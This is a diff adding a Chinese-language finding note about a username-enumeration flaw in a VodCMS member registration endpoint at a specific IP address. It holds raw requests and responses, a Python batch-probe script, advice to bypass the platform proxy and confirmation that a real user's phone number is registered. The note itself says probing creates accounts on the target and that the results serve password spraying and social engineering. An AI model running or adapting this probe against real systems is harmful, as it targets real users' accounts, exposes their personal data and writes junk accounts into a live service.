@@ -1,0 +1,94 @@
+## VodCMS :8088 会员注册接口用户名枚举 oracle
+
+### 前置条件
+- `http://<target>:8088` 明文 HTTP 可达（VodCMS 影视线，前台 `/user/login` 引用 `/js/member-auth.js`）
+- 零凭据，匿名可调；目标开放会员注册
+- 必须直连：`curl --noproxy '*'`，python `requests(trust_env=False)`；走 mitm/平台代理会拿到挑战页 → 假 200 / 非 JSON 的假阴性
+
+### 实测请求（2026-11-19，182.16.13.234:8088）
+
+已存在用户名：
+```
+POST /api/v1/member/register HTTP/1.1
+Host: 182.16.13.234:8088
+Content-Type: application/json
+
+{"username":"mtest82275","password":"Xx!12345678","nickname":"nk"}
+```
+```
+HTTP/1.1 200
+{"code":1,"msg":"用户名已存在","data":null}
+```
+
+手机号形式用户名（站内 id=6 的真实账号）：
+```
+POST /api/v1/member/register HTTP/1.1
+Host: 182.16.13.234:8088
+Content-Type: application/json
+
+{"username":"15888888888","password":"Xx!12345678","nickname":"nk"}
+```
+```
+HTTP/1.1 200
+{"code":1,"msg":"用户名已存在","data":null}
+```
+
+阴性基线（随机不存在用户名，会真建号）：
+```
+POST /api/v1/member/register HTTP/1.1
+Host: 182.16.13.234:8088
+Content-Type: application/json
+
+{"username":"zz_nonexist_18864","password":"Xx!12345678","nickname":"nk"}
+```
+```
+HTTP/1.1 200
+{"code":0,"msg":"success","data":{"member":{"id":21,"username":"zz_nonexist_18864","nickname":"nk"}}}
+```
+
+### 判据
+- `code=1` + `msg="用户名已存在"` → 账号存在
+- `code=0` + `msg="success"` + `data.member` → 账号不存在（顺带建号）
+- 两者 HTTP 状态码均为 200，只能比对 body 的 `code`/`msg`
+
+### 观测到的防护缺失
+- 无图形验证码、无短信验证
+- 无速率限制：三次串行请求（间隔约 1s）无 429、无锁定
+- 无失败计数/封禁
+
+### 影响面
+- 匿名者可逐条确认任意用户名是否存在
+- 站内存在「用户名 = 手机号」的账号（id=6 / 15888888888），故可等价用于确认手机号是否已注册
+- 不直接泄露口令或资料；价值在于为口令喷洒/社工做定向筛选，以及泄露站内用户规模
+
+### 批量探测参考（python3）
+```python
+import json, time, urllib.request
+
+BASE = "http://182.16.13.234:8088/api/v1/member/register"
+
+def probe(username):
+    body = json.dumps({"username": username, "password": "Xx!12345678", "nickname": "nk"}).encode()
+    req = urllib.request.Request(BASE, data=body, headers={"Content-Type": "application/json"})
+    try:
+        r = urllib.request.urlopen(req, timeout=8)
+        j = json.loads(r.read().decode())
+    except Exception as e:
+        return "ERROR", str(e)
+    if j.get("code") == 1 and "已存在" in (j.get("msg") or ""):
+        return "EXISTS", j
+    if j.get("code") == 0:
+        return "ABSENT", j      # 注意：已建号
+    return "UNKNOWN", j
+
+for u in ["15888888888", "zz_nonexist_abcdef"]:
+    print(u, probe(u))
+    time.sleep(1.5)
+```
+
+### 失败原因排查
+1. 响应不是 JSON / 返回代理挑战页 → 走了系统代理，加 `--noproxy '*'` 或 `trust_env=False`
+2. 返回「注册已关闭」/需邀请码 → 目标未开放注册，oracle 不成立
+3. 405 / 参数错误 → 必须是 POST + `application/json`
+4. 全部返回 success → 每个候选都被建号，注意区分「本来就不存在」；先用唯一随机名做基线
+5. 同产品多节点（.234–.238）共享后端用户库，探测任意一台结果一致，但不要多节点重复刷同一用户名
